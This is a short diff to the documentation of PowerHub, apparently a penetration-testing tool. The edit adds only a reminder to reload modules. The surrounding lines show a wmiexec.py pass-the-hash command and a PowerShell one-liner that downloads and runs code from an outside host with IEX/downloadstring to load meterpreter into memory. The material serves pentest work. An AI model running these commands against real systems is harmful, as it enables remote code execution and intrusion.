@@ -14,7 +14,7 @@ wmiexec.py -hashes :deadbeef0000000000000000deadbeef \
 
 ## Meterpreter
 
-Let's say you want to execute a meterpreter in memory, then you do this after placing `meterpreter.exe` in `$XDG_DATA_HOME/powerhub/modules/exe`:
+Let's say you want to execute a meterpreter in memory, then you do this after placing `meterpreter.exe` in `$XDG_DATA_HOME/powerhub/modules/exe` (don't forget to reload the modules!):
 
 ```
 PS C:\Users\pentestuser> $K=new-object net.webclient;IEX $K.downloadstring("http://10.0.100.13:8000/0");
